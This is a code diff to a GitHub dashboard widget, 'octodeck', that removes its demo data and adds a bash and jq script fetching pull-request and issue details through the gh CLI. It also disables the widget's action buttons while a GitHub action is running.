-        ] },
-      { id: "PRRT_demo_thread_2", resolved: true, outdated: false, path: "src/ui/MonthLabels.tsx", line: 8,
-        comments: [
-          { author: "octocat", body: "Nice cleanup of the month calculation.", at: "2026-12-29T06:50:00Z", ts: DEMO_NOW - 3000, url: "https://github.com/octodeck/lab/pull/14#discussion_r3" }
-        ] }
-    ]
-  }
-  let demoIssue = {
-    ok: true, ts: DEMO_NOW, repo: "octodeck/lab", kind: "issue", number: 12, error: "",
-    item: {
-      title: "Pin repositories from the deck", state: "open", draft: false, merged: false,
-      body: "Let pinned repositories be managed straight from the deck, with a filter and a cap of twelve entries.",
-      author: "djoystick", avatar: "", url: "https://github.com/octodeck/lab/issues/12",
-      updated: "2026-12-28T22:00:00Z", additions: 0, deletions: 0, files: 0,
-      head: "", base: "", comments: 2,
-      labels: [{ name: "enhancement", color: "a2eeef" }, { name: "good first issue", color: "7057ff" }]
-    },
-    comments: [
-      { author: "octocat", body: "A compact filter plus a 12-repo cap sounds right for the 6×3 tile.", at: "2026-12-28T20:15:00Z", ts: DEMO_NOW - 40000 },
-      { author: "djoystick", body: "I'll keep the pinned list sorted by recent activity.", at: "2026-12-28T21:30:00Z", ts: DEMO_NOW - 39000 }
-    ],
-    files: [], commits: [], checks: [], threads: []
-  }
+  let detailScript = """
+set -u
+K=${1:-}
+R=${2:-}
+N=${3:-}
+now_ts=$(date +%s)
+num_safe=0
+case "$N" in ""|*[!0-9]*) ;; *) num_safe=$N ;; esac
+fail() { jq -n --arg e "$1" --arg r "$R" --arg k "$K" --argjson n "$num_safe" --argjson ts "$now_ts" '{ok:false, ts:$ts, repo:$r, kind:$k, number:$n, error:$e, item:{}, comments:[], files:[], commits:[], checks:[], threads:[]}'; }
+if [ "$K" != "pr" ] && [ "$K" != "issue" ]; then fail "No item selected"; exit 0; fi
+if [ -z "$R" ] || [ "$R" = "null" ]; then fail "No repository selected"; exit 0; fi
+case "$R" in *[!A-Za-z0-9_./-]*|*/*/*|/*|*/|*".."*) fail "Invalid repository name"; exit 0 ;; esac
+case "$N" in ""|*[!0-9]*|0) fail "Invalid number"; exit 0 ;; esac
+owner=${R%%/*}; name=${R#*/}
+if [ -z "$owner" ] || [ -z "$name" ]; then fail "Invalid repository name"; exit 0; fi
+if ! command -v gh >/dev/null 2>&1; then fail "github-cli (gh) is not installed"; exit 0; fi
+if ! gh auth status >/dev/null 2>&1; then fail "Not signed in to GitHub"; exit 0; fi
+tmp=$(mktemp -d 2>/dev/null) || { fail "Could not create a temporary folder"; exit 0; }
+trap 'rm -rf "$tmp"' EXIT
+echo '[]' > "$tmp/files.json"
+echo '[]' > "$tmp/commits.json"
+echo '{"check_runs":[]}' > "$tmp/checks.json"
+echo '{}' > "$tmp/threads.json"
+if [ "$K" = "pr" ]; then ep="pulls/$N"; else ep="issues/$N"; fi
+if ! gh api "repos/$R/$ep" > "$tmp/item.json" 2> "$tmp/item.err"; then
+  err=$(jq -r '.message // empty' "$tmp/item.json" 2>/dev/null)
+  [ -z "$err" ] && err=$(head -c 300 "$tmp/item.err" | tr '\n\r' '  ')
+  [ -z "$err" ] && err="Item not found or not accessible"
+  fail "$err"
+  exit 0
+fi
+gh api "repos/$R/issues/$N/comments?per_page=30" > "$tmp/comments.json" 2>/dev/null || echo '[]' > "$tmp/comments.json"
+if [ "$K" = "pr" ]; then
+  gh api "repos/$R/pulls/$N/files?per_page=30" > "$tmp/files.json" 2>/dev/null || echo '[]' > "$tmp/files.json"
+  gh api "repos/$R/pulls/$N/commits?per_page=20" > "$tmp/commits.json" 2>/dev/null || echo '[]' > "$tmp/commits.json"
+  head_sha=$(jq -r '.head.sha // empty' "$tmp/item.json" 2>/dev/null)
+  case "$head_sha" in *[!0-9a-fA-F]*|"") head_sha="" ;; esac
+  if [ -n "$head_sha" ]; then
+    gh api "repos/$R/commits/$head_sha/check-runs?per_page=30" > "$tmp/checks.json" 2>/dev/null || echo '{"check_runs":[]}' > "$tmp/checks.json"
+  fi
+  query='query($owner:String!,$name:String!,$number:Int!){repository(owner:$owner,name:$name){pullRequest(number:$number){reviewThreads(first:30){nodes{id isResolved isOutdated path line originalLine comments(first:6){nodes{author{login}body createdAt url}}}}}}}'
+  gh api graphql -f query="$query" -f owner="$owner" -f name="$name" -F number="$N" > "$tmp/threads.json" 2>/dev/null || echo '{}' > "$tmp/threads.json"
+fi
+jq -n --argjson ts "$now_ts" --arg repo "$R" --arg kind "$K" --argjson num "$N" \
+  --slurpfile item "$tmp/item.json" --slurpfile comments "$tmp/comments.json" \
+  --slurpfile files "$tmp/files.json" --slurpfile commits "$tmp/commits.json" \
+  --slurpfile checks "$tmp/checks.json" --slurpfile threads "$tmp/threads.json" '
+  $item[0] as $i
+  | {
+      ok: true, ts: $ts, repo: $repo, kind: $kind, number: $num, error: "",
+      item: {
+        title: ($i.title // ""),
+        state: ($i.state // ""),
+        draft: ($i.draft // false),
+        merged: ($i.merged // false),
+        body: (($i.body // "") | .[0:1400]),
+        author: ($i.user.login // "ghost"),
+        avatar: ($i.user.avatar_url // ""),
+        url: ($i.html_url // ("https://github.com/" + $repo + (if $kind == "pr" then "/pull/" else "/issues/" end) + ($num | tostring))),
+        updated: ($i.updated_at // ""),
+        additions: ($i.additions // 0),
+        deletions: ($i.deletions // 0),
+        files: ($i.changed_files // 0),
+        head: ($i.head.ref // ""),
+        base: ($i.base.ref // ""),
+        comments: ($i.comments // 0),
+        labels: [ ($i.labels // [])[]? | {name: (.name // ""), color: (.color // "")} ]
+      },
+      comments: [ $comments[0]? // [] | .[]? | {
+        author: (.user.login // "ghost"),
+        body: ((.body // "") | .[0:900]),
+        at: (.created_at // ""),
+        ts: ((.created_at // "") | try fromdateiso8601 catch 0)
+      } ],
+      files: (
+        if $kind == "pr" then [ ($files[0]? // [])[]? | {
+          path: (.filename // ""),
+          status: (.status // "modified"),
+          additions: (.additions // 0),
+          deletions: (.deletions // 0),
+          changes: (.changes // 0),
+          patch: ((.patch // "") | .[0:900])
+        } ] else [] end
+      ),
+      commits: (
+        if $kind == "pr" then [ ($commits[0]? // [])[]? | {
+          sha: ((.sha // "") | .[0:7]),
+          message: ((((.commit.message // "") | split("\n")[0]) // "")[0:100]),
+          author: (.author.login // .commit.author.name // "ghost"),
+          at: (.commit.author.date // ""),
+          ts: ((.commit.author.date // "") | try fromdateiso8601 catch 0),
+          url: ("https://github.com/" + $repo + "/commit/" + (.sha // ""))
+        } ] else [] end
+      ),
+      checks: (
+        if $kind == "pr" then [ ($checks[0]?.check_runs? // [])[]? | {
+          name: (.name // "check"),
+          status: (.status // ""),
+          conclusion: (.conclusion // ""),
+          app: (.app.slug // ""),
+          url: (.html_url // .details_url // ""),
+          at: (.completed_at // .started_at // ""),
+          ts: ((.completed_at // .started_at // "") | try fromdateiso8601 catch 0)
+        } ] else [] end
+      ),
+      threads: (
+        if $kind == "pr" then [ ($threads[0]?.data.repository.pullRequest.reviewThreads.nodes? // [])[]? | {
+          id: (.id // ""),
+          resolved: (.isResolved // false),
+          outdated: (.isOutdated // false),
+          path: (.path // ""),
+          line: (.line // .originalLine // 0),
+          comments: [ (.comments.nodes? // [])[]? | {
+            author: (.author.login // "ghost"),
+            body: ((.body // "") | .[0:700]),
+            at: (.createdAt // ""),
+            ts: ((.createdAt // "") | try fromdateiso8601 catch 0),
+            url: (.url // "")
+          } ]
+        } ] else [] end
+      )
+    }
+'
+"""
+  source detailData = cmd("bash -c ${sh(detailScript)} octodeck ${sh(detailKind)} ${sh(detailRepo)} ${sh(detailNum)}") every 2m json timeout 40s
 
   // ---------- HUD palette ----------
   let hudAmber = hudTheme == 2
@@ -380,13 +695,13 @@ widget "octodeck" {
   let themeLabel = hudAmber ? str.themeAmber : hudPaper ? str.themePaper : str.themeStd
 
   // ---------- derived data ----------
-  let nowTs = demo ? DEMO_NOW : (now ?? 0)
-  let D = demo ? demoDash : (dash ?? {})
-  let loggedIn = demo || (dash != null && dash.auth == true && (dash.login ?? "") != "")
+  let nowTs = now ?? 0
+  let D = dash ?? {}
+  let loggedIn = dash != null && dash.auth == true && (dash.login ?? "") != ""
   let authError = D.error ?? ""
   let ghMissing = contains(lower(authError), "not installed")
   let scopesHint = any(D.errors ?? [], e => contains(lower(e), "scope") || contains(lower(e), "not accessible") || contains(lower(e), "forbidden"))
-  let W = demo ? demoWatch : (watchData ?? {})
+  let W = watchData ?? {}
   let allW = W.repos ?? []
   let repos = allW.filter(r => any(watch, w => lower(w) == lower(r.repo)))
   let wLoaded = (W.ts ?? 0) > 0
@@ -394,11 +709,9 @@ widget "octodeck" {
   let watchPartial = watchErr == "" && wLoaded && len(watch) > 0 && len(repos) < len(watch)
   let watchEmptyBusy = len(watch) > 0 && len(repos) == 0 && watchErr == "" && !wLoaded
   let watchWarn = watchPartial ? (len(W.errors ?? []) > 0 ? str.watchPartial + " " + join(W.errors ?? [], "; ") : str.watchPartial) : ""
-  let demoDetailHit = demo && detailKind == "pr" && detailRepo == "octodeck/lab" && detailNum == 14
-  let demoIssueHit = demo && detailKind == "issue" && detailRepo == "octodeck/lab" && detailNum == 12
   let detailMatch = detailData != null && detailData.kind == detailKind && detailData.repo == detailRepo && detailData.number == detailNum
-  let detailDataFresh = demoDetailHit || demoIssueHit || detailMatch
-  let DD = demoDetailHit ? demoDetail : demoIssueHit ? demoIssue : detailDataFresh ? detailData : {}
+  let detailDataFresh = detailMatch
+  let DD = detailDataFresh ? detailData : {}
   let DI = DD.item ?? {}
   let dFiles = DD.files ?? []
   let dCommits = DD.commits ?? []
@@ -408,7 +721,7 @@ widget "octodeck" {
   let detailErr = DD.ok == false ? (DD.error ?? str.error) : ""
   let detailOpen = detailKind != "" && detailRepo != "" && detailNum > 0
   let detailClosed = (DI.state ?? "") == "closed" || DI.merged == true
-  let RD = demo && lower(selRepo) == "octodeck/lab" ? demoRepo : (repoData ?? {})
+  let RD = repoData ?? {}
   let hasRD = selRepo != "" && RD != null && lower(RD.repo ?? "") == lower(selRepo) && (RD.ts ?? 0) > 0
   let R = hasRD && RD.info != null ? RD.info : {}
   let rIssues = hasRD ? (RD.issues ?? []) : []
@@ -447,7 +760,7 @@ widget "octodeck" {
 
   let tileCompact = (tileWidth ?? 400) < 290 || (tileHeight ?? 200) < 142
   let tileRepoLimit = (tileHeight ?? 200) >= 210 ? 4 : 2
-  let tileSync = !demo && dash == null
+  let tileSync = dash == null
   let tileStatus = tileSync ? str.tileSyncing : !loggedIn ? str.tileNoLink : D.stale == true ? str.tileCache : str.tileLive
   let tileStatusTint = tileSync ? uiAccent : !loggedIn ? uiMuted : D.stale == true ? uiMaybe : uiYes
   let canBack = detailOpen || confirm != "" || sheet != "" || selRepo != "" || tab != "deck"
@@ -736,36 +1049,39 @@ widget "octodeck" {
       border: 1
       borderColor: alpha(uiAccent, 0.36)
       align: center
+      opacity: actRunning ? 0.45 : 1
       scale: pressKey == "back" ? 0.86 : 1
       animate scale: spring(0.42, 540)
-      onPress: pressKey = "back"
+      onPress: { if !actRunning { pressKey = "back" } }
       onRelease: { if pressKey == "back" { pressKey = "" } }
       onTap: {
-        pressKey = ""
-        haptic("light")
-        if confirm != "" {
-          confirm = ""
-          confirmLabel = ""
-        } else if sheet != "" {
-          sheet = ""
-          draft = ""
-          draft2 = ""
-          draft3 = ""
-          ctxThread = ""
-          warn = ""
-        } else if detailOpen {
-          detailKind = ""
-          detailRepo = ""
-          detailNum = 0
-          dtab = "overview"
-          dfile = ""
-          ctxThread = ""
-        } else if selRepo != "" {
-          selRepo = ""
-          rsec = "overview"
-        } else {
-          tab = "deck"
-          q = ""
+        if !actRunning {
+          pressKey = ""
+          haptic("light")
+          if confirm != "" {
+            confirm = ""
+            confirmLabel = ""
+          } else if sheet != "" {
+            sheet = ""
+            draft = ""
+            draft2 = ""
+            draft3 = ""
+            ctxThread = ""
+            warn = ""
+          } else if detailOpen {
+            detailKind = ""
+            detailRepo = ""
+            detailNum = 0
+            dtab = "overview"
+            dfile = ""
+            ctxThread = ""
+          } else if selRepo != "" {
+            selRepo = ""
+            rsec = "overview"
+          } else {
+            tab = "deck"
+            q = ""
+          }
         }
       }
       Glyph { kind: "back"; size: 15; tint: uiAccent }
@@ -854,6 +1170,7 @@ widget "octodeck" {
 
   component ActionBtn(label, verb, arg = "", kind = "soft", tint = uiAccent, disabled = false) {
     let pk = "ab:" + verb + ":" + arg
+    let off = disabled || actRunning
     Text {
       text: upper(label)
       font: mono
@@ -863,23 +1180,24 @@ widget "octodeck" {
       maxLines: 1
       padding: [9, 5]
       radius: 2 * corners
-      background: kind == "solid" ? tint : kind == "soft" ? alpha(tint, disabled ? 0.06 : 0.12) : alpha(uiFg, 0.03)
+      background: kind == "solid" ? tint : kind == "soft" ? alpha(tint, off ? 0.06 : 0.12) : alpha(uiFg, 0.03)
       border: 1
-      borderColor: kind == "ghost" ? uiLine : alpha(tint, disabled ? 0.2 : 0.5)
-      opacity: disabled ? 0.45 : 1
+      borderColor: kind == "ghost" ? uiLine : alpha(tint, off ? 0.2 : 0.5)
+      opacity: off ? 0.45 : 1
       color: kind == "solid" ? uiBg : kind == "soft" ? tint : uiFg
       scale: pressKey == pk ? 0.92 : 1
       animate scale: spring(0.4, 560)
       animate background: tween(180ms, "out")
       animate color: tween(160ms, "out")
-      onPress: { if !disabled { pressKey = pk } }
+      onPress: { if !off { pressKey = pk } }
       onRelease: { if pressKey == pk { pressKey = "" } }
-      onTap: { if !disabled { pressKey = ""; act = verb + ":" + arg; haptic("light") } }
+      onTap: { if !off { pressKey = ""; act = verb + ":" + arg; haptic("light") } }
     }
   }
 
   component ConfirmBtn(label, verb, arg, ask, kind = "soft", tint = uiAccent) {
     let pk = "cb:" + verb + ":" + arg
+    let off = actRunning
     Text {
       text: upper(label)
       font: mono
@@ -889,17 +1207,18 @@ widget "octodeck" {
       maxLines: 1
       padding: [9, 5]
       radius: 2 * corners
-      background: kind == "solid" ? tint : alpha(tint, 0.12)
+      background: kind == "solid" ? tint : alpha(tint, off ? 0.06 : 0.12)
       border: 1
-      borderColor: kind == "solid" ? alpha(tint, 0.8) : alpha(tint, 0.5)
+      borderColor: kind == "solid" ? alpha(tint, 0.8) : alpha(tint, off ? 0.2 : 0.5)
+      opacity: off ? 0.45 : 1
       color: kind == "solid" ? uiBg : tint
       scale: pressKey == pk ? 0.92 : 1
       animate scale: spring(0.4, 560)
       animate background: tween(180ms, "out")
       animate color: tween(160ms, "out")
-      onPress: pressKey = pk
+      onPress: { if !off { pressKey = pk } }
       onRelease: { if pressKey == pk { pressKey = "" } }
-      onTap: { pressKey = ""; warn = ""; out = ""; outLabel = ""; confirm = verb + ":" + arg; confirmLabel = ask; haptic("light") }
+      onTap: { if !off { pressKey = ""; warn = ""; out = ""; outLabel = ""; confirm = verb + ":" + arg; confirmLabel = ask; haptic("light") } }
     }
   }
 
@@ -2072,6 +2391,7 @@ widget "octodeck" {
   }
 
   component ConfirmView() {
+    let off = actRunning
     Column {
       fill: true
       scroll: true
@@ -2089,7 +2409,7 @@ widget "octodeck" {
         Row {
           gap: 8
           align: center
-          Text { text: str.cancel; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; scale: pressKey == "cvcancel" ? 0.93 : 1; animate scale: spring(0.4, 560); onPress: pressKey = "cvcancel"; onRelease: { if pressKey == "cvcancel" { pressKey = "" } }; onTap: { pressKey = ""; confirm = ""; confirmLabel = ""; haptic("light") } }
+          Text { text: str.cancel; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; opacity: off ? 0.45 : 1; scale: pressKey == "cvcancel" ? 0.93 : 1; animate scale: spring(0.4, 560); onPress: { if !off { pressKey = "cvcancel" } }; onRelease: { if pressKey == "cvcancel" { pressKey = "" } }; onTap: { if !off { pressKey = ""; confirm = ""; confirmLabel = ""; haptic("light") } } }
           Text {
             text: upper(str.confirm)
             font: mono
@@ -2105,11 +2425,12 @@ widget "octodeck" {
             border: 1
             borderColor: alpha(uiAccent, 0.8)
             color: uiBg
+            opacity: off ? 0.45 : 1
             scale: pressKey == "cvok" ? 0.93 : 1
             animate scale: spring(0.4, 560)
-            onPress: pressKey = "cvok"
+            onPress: { if !off { pressKey = "cvok" } }
             onRelease: { if pressKey == "cvok" { pressKey = "" } }
-            onTap: { pressKey = ""; let c = confirm; confirm = ""; confirmLabel = ""; act = c; haptic("light") }
+            onTap: { if !off { pressKey = ""; let c = confirm; act = c; haptic("light") } }
           }
         }
       }
@@ -2129,6 +2450,7 @@ widget "octodeck" {
     let submitLabel = sh == "comment" ? str.post : sh == "review" ? (ctxMode == "approve" ? str.approve : str.requestChanges) : (sh == "issue" || sh == "repo") ? str.create : sh == "release" ? str.publish : str.save
     let showMore = sh == "issue" || sh == "release" || sh == "repo" || sh == "status"
     let showLabel1 = sh == "issue" || sh == "release" || sh == "repo" || sh == "status"
+    let off = actRunning
     Column {
       fill: true
       scroll: true
@@ -2204,7 +2526,7 @@ widget "octodeck" {
         Row {
           gap: 8
           align: center
-          Text { text: str.cancel; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; scale: pressKey == "shcancel" ? 0.93 : 1; animate scale: spring(0.4, 560); onPress: pressKey = "shcancel"; onRelease: { if pressKey == "shcancel" { pressKey = "" } }; onTap: { pressKey = ""; sheet = ""; draft = ""; draft2 = ""; draft3 = ""; ctxThread = ""; warn = ""; haptic("light") } }
+          Text { text: str.cancel; font: mono; fontSize: 10; bold: true; maxLines: 1; letterSpacing: 0.5; padding: [11, 7]; border: 1; borderColor: uiLine; radius: 2 * corners; background: alpha(uiFg, 0.03); color: uiFg; opacity: off ? 0.45 : 1; scale: pressKey == "shcancel" ? 0.93 : 1; animate scale: spring(0.4, 560); onPress: { if !off { pressKey = "shcancel" } }; onRelease: { if pressKey == "shcancel" { pressKey = "" } }; onTap: { if !off { pressKey = ""; sheet = ""; draft = ""; draft2 = ""; draft3 = ""; ctxThread = ""; warn = ""; haptic("light") } } }
           Text {
             text: upper(submitLabel)
             font: mono
@@ -2220,29 +2542,32 @@ widget "octodeck" {
             border: 1
             borderColor: uiLine
             color: uiBg
+            opacity: off ? 0.45 : 1
             scale: pressKey == "shok" ? 0.94 : 1
             animate scale: spring(0.4, 560)
-            onPress: pressKey = "shok"
+            onPress: { if !off { pressKey = "shok" } }
             onRelease: { if pressKey == "shok" { pressKey = "" } }
             onTap: {
-              pressKey = ""
-              if sh == "comment" {
-                if trim(draft) == "" { warn = str.needComment } else { warn = ""; act = "comment"; haptic("light") }
-              } else if sh == "review" {
-                if ctxMode == "changes" && trim(draft) == "" { warn = str.needBody } else { warn = ""; act = ctxMode == "approve" ? "approve" : "changes"; haptic("light") }
-              } else if sh == "issue" {
-                let t = trim(draft)
-                if t == "" { warn = str.needTitle } else { warn = ""; confirm = "newissue"; confirmLabel = str.confirmCreateIssue(ctxRepo, t); haptic("light") }
-              } else if sh == "release" {
-                let t = trim(draft)
-                if match(t, "^[A-Za-z0-9._/-]+$") == null || contains(t, "..") { warn = str.needTag } else { warn = ""; confirm = "newrelease"; confirmLabel = str.confirmCreateRelease(ctxRepo, t); haptic("light") }
-              } else if sh == "repo" {
-                let n = trim(draft)
-                if match(n, "^[A-Za-z0-9_.-]+$") == null || contains(n, "..") { warn = str.needRepoName } else { let full = (D.login ?? "") != "" ? (D.login + "/" + n) : n; warn = ""; confirm = "newrepo"; confirmLabel = str.confirmCreateRepo(full); haptic("light") }
-              } else if sh == "bio" {
-                warn = ""; act = "bio"; haptic("light")
-              } else if sh == "status" {
-                if trim(draft) == "" && trim(draft2) != "" { warn = str.needStatus } else { warn = ""; act = "status"; haptic("light") }
+              if !off {
+                pressKey = ""
+                if sh == "comment" {
+                  if trim(draft) == "" { warn = str.needComment } else { warn = ""; act = "comment"; haptic("light") }
+                } else if sh == "review" {
+                  if ctxMode == "changes" && trim(draft) == "" { warn = str.needBody } else { warn = ""; act = ctxMode == "approve" ? "approve" : "changes"; haptic("light") }
+                } else if sh == "issue" {
+                  let t = trim(draft)
+                  if t == "" { warn = str.needTitle } else { warn = ""; confirm = "newissue"; confirmLabel = str.confirmCreateIssue(ctxRepo, t); haptic("light") }
+                } else if sh == "release" {
+                  let t = trim(draft)
+                  if match(t, "^[A-Za-z0-9._/-]+$") == null || contains(t, "..") { warn = str.needTag } else { warn = ""; confirm = "newrelease"; confirmLabel = str.confirmCreateRelease(ctxRepo, t); haptic("light") }
+                } else if sh == "repo" {
+                  let n = trim(draft)
+                  if match(n, "^[A-Za-z0-9_.-]+$") == null || contains(n, "..") { warn = str.needRepoName } else { let full = (D.login ?? "") != "" ? (D.login + "/" + n) : n; warn = ""; confirm = "newrepo"; confirmLabel = str.confirmCreateRepo(full); haptic("light") }
+                } else if sh == "bio" {
+                  warn = ""; act = "bio"; haptic("light")
+                } else if sh == "status" {
+                  if trim(draft) == "" && trim(draft2) != "" { warn = str.needStatus } else { warn = ""; act = "status"; haptic("light") }
+                }
               }
             }
           }
@@ -2266,300 +2591,321 @@ widget "octodeck" {
       let ctxNumOk = match("${ctxNum}", "^[0-9]+$") != null && num(ctxNum, 0) > 0
       let numOk = match(aNum, "^[0-9]+$") != null && aNum != "0"
       let threadOk = match(arg, "^[0-9]+$") != null
-      warn = ""
-      out = ""
-      outLabel = ""
-      if verb == "readthread" {
-        if !threadOk {
-          warn = str.badSelection
-        } else {
-          run("gh api -X PATCH notifications/threads/${sh(arg)} -f last_read=$(date -u +%Y-%m-%dT%H:%M:%SZ) >/dev/null 2>&1")
-          outLabel = str.done
-          out = str.markingRead
-          refresh()
-          haptic("light")
-        }
-      } else if verb == "readall" {
-        run("gh api -X PUT notifications -f last_read_at=$(date -u +%Y-%m-%dT%H:%M:%SZ) >/dev/null 2>&1")
-        outLabel = str.done
-        out = str.markingAll
-        refresh()
-        haptic("light")
-      } else if verb == "comment" {
-        let tid = trim(ctxThread)
-        if ctxKind == "thread" {
-          if match(tid, "^[A-Za-z0-9_+/=-]{4,200}$") == null || !repoOk || !ctxNumOk {
+      if !actRunning {
+        warn = ""
+        out = ""
+        outLabel = ""
+        if verb == "readthread" {
+          if !threadOk {
+            warn = str.badSelection
+          } else {
+            actMsg = str.markingRead
+            actClose = false
+            actAddPin = ""
+            actRunning = true
+            actRes = "pending"
+            actRes = run("o=$(gh api -X PATCH notifications/threads/${sh(arg)} -f last_read=$(date -u +%Y-%m-%dT%H:%M:%SZ) 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+          }
+        } else if verb == "readall" {
+          actMsg = str.markingAll
+          actClose = false
+          actAddPin = ""
+          actRunning = true
+          actRes = "pending"
+          actRes = run("o=$(gh api -X PUT notifications -f last_read_at=$(date -u +%Y-%m-%dT%H:%M:%SZ) 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+        } else if verb == "comment" {
+          let tid = trim(ctxThread)
+          if ctxKind == "thread" {
+            if match(tid, "^[A-Za-z0-9_+/=-]{4,200}$") == null || !repoOk || !ctxNumOk {
+              warn = str.badSelection
+            } else if trim(draft) == "" {
+              warn = str.needComment
+            } else {
+              actMsg = str.commenting
+              actClose = true
+              actAddPin = ""
+              actRunning = true
+              actRes = "pending"
+              actRes = run("o=$(gh api graphql -f query='mutation($t:ID!,$b:String!){addPullRequestReviewThreadReply(input:{pullRequestReviewThreadId:$t,body:$b}){comment{id}}}' -F t=${sh(tid)} -f b=${sh(trim(draft))} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          } else if !repoOk || !ctxNumOk {
             warn = str.badSelection
           } else if trim(draft) == "" {
             warn = str.needComment
           } else {
-            run("gh api graphql -f query='mutation($t:ID!,$b:String!){addPullRequestReviewThreadReply(input:{pullRequestReviewThreadId:$t,body:$b}){comment{id}}}' -F t=${sh(tid)} -f b=${sh(trim(draft))} >/dev/null 2>&1")
+            actMsg = str.commenting
+            actClose = true
+            actAddPin = ""
+            actRunning = true
+            actRes = "pending"
+            actRes = run("o=$(gh issue comment -R ${sh(ctxRepo)} ${sh(ctxNum)} -b ${sh(trim(draft))} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+          }
+        } else if verb == "resolve" || verb == "unresolve" {
+          let tid = trim(arg)
+          if match(tid, "^[A-Za-z0-9_+/=-]{4,200}$") == null {
+            warn = str.badSelection
+          } else {
+            actClose = false
+            actAddPin = ""
+            actMsg = verb == "resolve" ? str.threadResolvedMsg : str.threadReopenedMsg
+            actRunning = true
+            actRes = "pending"
+            if verb == "resolve" {
+              actRes = run("o=$(gh api graphql -f query='mutation($id:ID!){resolveReviewThread(input:{threadId:$id}){thread{isResolved}}}' -F id=${sh(tid)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            } else {
+              actRes = run("o=$(gh api graphql -f query='mutation($id:ID!){unresolveReviewThread(input:{threadId:$id}){thread{isResolved}}}' -F id=${sh(tid)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          }
+        } else if verb == "approve" || verb == "changes" {
+          let body = trim(draft)
+          if !repoOk || !ctxNumOk {
+            warn = str.badSelection
+          } else if verb == "changes" && body == "" {
+            warn = str.needBody
+          } else {
+            actClose = true
+            actAddPin = ""
+            actMsg = verb == "approve" ? str.approving : str.requesting
+            actRunning = true
+            actRes = "pending"
+            if verb == "approve" {
+              if body == "" {
+                actRes = run("o=$(gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --approve 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+              } else {
+                actRes = run("o=$(gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --approve -b ${sh(body)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+              }
+            } else {
+              actRes = run("o=$(gh pr review -R ${sh(ctxRepo)} ${sh(ctxNum)} --request-changes -b ${sh(body)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          }
+        } else if verb == "close" || verb == "reopen" {
+          let cp = split(arg, ":")
+          let ck = cp[0] ?? ""
+          let cr = cp[1] ?? ""
+          let cn = cp[2] ?? ""
+          let crOk = match(cr, "^[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+$") != null && !contains(cr, "..")
+          let cnOk = match(cn, "^[0-9]+$") != null && cn != "0"
+          if (ck != "pr" && ck != "issue") || !crOk || !cnOk {
+            warn = str.badSelection
+          } else {
+            actClose = true
+            actAddPin = ""
+            actMsg = verb == "close" ? str.closing : str.reopening
+            actRunning = true
+            actRes = "pending"
+            if ck == "pr" {
+              if verb == "close" {
+                actRes = run("o=$(gh pr close -R ${sh(cr)} ${sh(cn)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+              } else {
+                actRes = run("o=$(gh pr reopen -R ${sh(cr)} ${sh(cn)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+              }
+            } else {
+              if verb == "close" {
+                actRes = run("o=$(gh issue close -R ${sh(cr)} ${sh(cn)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+              } else {
+                actRes = run("o=$(gh issue reopen -R ${sh(cr)} ${sh(cn)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+              }
+            }
+          }
+        } else if verb == "merge" {
+          if !argRepoOk || !numOk {
+            warn = str.badSelection
+          } else {
+            actClose = true
+            actAddPin = ""
+            actMsg = str.merging
+            actRunning = true
+            actRes = "pending"
+            actRes = run("o=$(gh pr merge -R ${sh(aRepo)} ${sh(aNum)} --squash 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+          }
+        } else if verb == "star" || verb == "unstar" {
+          if !argRepoOk {
+            warn = str.invalidRepo
+          } else {
+            actClose = false
+            actAddPin = ""
+            actMsg = verb == "star" ? str.starring : str.unstarring
+            actRunning = true
+            actRes = "pending"
+            if verb == "star" {
+              actRes = run("o=$(gh api -X PUT user/starred/${sh(arg)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            } else {
+              actRes = run("o=$(gh api -X DELETE user/starred/${sh(arg)} 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          }
+        } else if verb == "watch" || verb == "unwatch" {
+          if !argRepoOk {
+            warn = str.invalidRepo
+          } else {
+            actClose = false
+            actAddPin = ""
+            actMsg = verb == "watch" ? str.watching : str.unwatching
+            actRunning = true
+            actRes = "pending"
+            if verb == "watch" {
+              actRes = run("o=$(gh api -X PUT repos/${sh(arg)}/subscription -f subscribed=true -f ignored=false 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            } else {
+              actRes = run("o=$(gh api -X DELETE repos/${sh(arg)}/subscription 2>&1) && printf 'OCTO_OK\\n' || printf 'OCTO_ERR\\n%s\\n' \"$o\"")
+            }
+          }
